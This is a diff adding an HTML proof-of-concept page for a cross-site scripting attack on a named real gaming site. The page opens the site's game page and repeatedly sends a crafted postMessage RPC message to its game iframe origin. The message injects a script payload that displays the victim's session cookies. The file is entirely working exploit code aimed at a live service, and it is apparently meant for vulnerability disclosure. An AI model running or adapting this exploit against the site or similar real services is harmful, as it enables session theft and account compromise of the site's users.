@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>PoC XSS</title></head>
+<body>
+<h3>XSS PoC</h3>
+<button id="go">Launch PoC</button>
+<pre id="log" style="white-space:pre-wrap;background:#eee;padding:8px;"></pre>
+
+<script>
+const TARGET_PARENT_PAGE = "https://www.nutaku.net/games/muv-luv/play/";
+const IFRAME_ORIGIN      = "https://gi.nutaku.com";
+
+const XSS_TYPE    = "onLoad";
+const XSS_PAYLOAD = "alert('XSS on ' + document.cookie)";
+
+function log(msg) {
+  console.log(msg);
+  document.getElementById("log").textContent += msg + "\n";
+}
+
+document.getElementById("go").addEventListener("click", () => {
+  const win = window.open(TARGET_PARENT_PAGE, "_blank");
+  if (!win) {
+    log("Popup blocked - allow popups for this origin and retry.");
+    return;
+  }
+  log("Opened target. Make sure you are logged in and the game has fully loaded in that tab, then wait...");
+
+  const maliciousMessage = {
+    command: "izanamirpc",
+    method: "notARealMethod_" + Math.random().toString(36).slice(2), 
+    parameters: [],
+    callbackId: 1,
+    type: XSS_TYPE,
+    payload: XSS_PAYLOAD
+  };
+
+  const trySend = () => {
+    let frameCount = -1;
+    try {
+      frameCount = win.frames.length;
+    } catch (e) {
+      log("Could not read win.frames (" + e.message + ") - likely Cross-Origin-Opener-Policy on the target blocking opener access. See fallback method below.");
+      return;
+    }
+    log("win.frames.length = " + frameCount);
+    if (frameCount === 0) {
+      log("No frames yet - target may still be loading / you may not be logged in / game iframe not yet injected. Will retry.");
+      return;
+    }
+    for (let i = 0; i < frameCount; i++) {
+      try {
+        win.frames[i].postMessage(maliciousMessage, IFRAME_ORIGIN);
+        log("Sent crafted message to win.frames[" + i + "]");
+      } catch (e) {
+        log("frame " + i + " postMessage failed: " + e.message);
+      }
+    }
+  };
+
+  [2000, 4000, 7000, 11000].forEach(ms => setTimeout(trySend, ms));
+});
+</script>
+
+
+</body>
+</html>
